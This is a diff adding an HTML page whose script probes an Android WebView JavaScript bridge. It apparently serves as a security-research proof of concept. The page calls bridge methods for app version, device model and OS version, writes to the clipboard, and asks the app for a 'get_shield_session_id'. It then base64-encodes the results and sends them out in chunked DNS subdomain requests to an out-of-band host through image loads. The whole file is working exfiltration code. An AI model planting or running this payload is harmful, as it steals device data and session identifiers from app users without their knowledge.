@@ -1,0 +1,33 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body style="font:12px monospace;padding:8px"><pre id="o">run</pre>
+<script>
+var Q=new URLSearchParams(location.search);
+var NONCE=Q.get('n')||'227190-n1';
+var WHO=Q.get('who')||'x';
+var TOKEN='ddf77c3d0924147b6c7b74a48de04558.oob.dreamxy.net';
+var out=[];
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+function b64(s){return btoa(unescape(encodeURIComponent(s))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');}
+function D(label){try{new Image().src='https://'+label+'.'+TOKEN+'/p.gif';}catch(e){}}
+function F(tag){ // send current out[] via chunked DNS labels
+  var s=b64(WHO+'#'+tag+'#'+out.join(' | '));
+  var i=0,n=0;
+  while(i<s.length){var c=s.substr(i,50);i+=50;n++;
+    D(WHO+'-'+tag+'-'+n+'-'+c);}
+  L('sent='+tag+' chunks='+n);
+}
+D(WHO+'-loaded');
+L('href='+location.href.slice(0,80));
+L('Android='+typeof window.Android);
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+var A=window.Android;
+if(A){
+  D(WHO+'-bridge-present');
+  try{L('ver='+A.getAppVersion());}catch(e){L('verERR='+e);}
+  try{L('model='+A.getDeviceModel());}catch(e){}
+  try{L('os='+A.getOsVersion());}catch(e){}
+  try{A.copyToClipboard('sample-clip-'+NONCE);L('clip=ok');}catch(e){L('clipERR='+e);}
+  try{A.postMessage(JSON.stringify({action:'get_shield_session_id'}));L('pm_shield=sent');}catch(e){L('pm_shieldERR='+e);}
+}else{D(WHO+'-bridge-absent');}
+F('t1');
+setTimeout(function(){F('t2');},5000);
+</script></body></html>
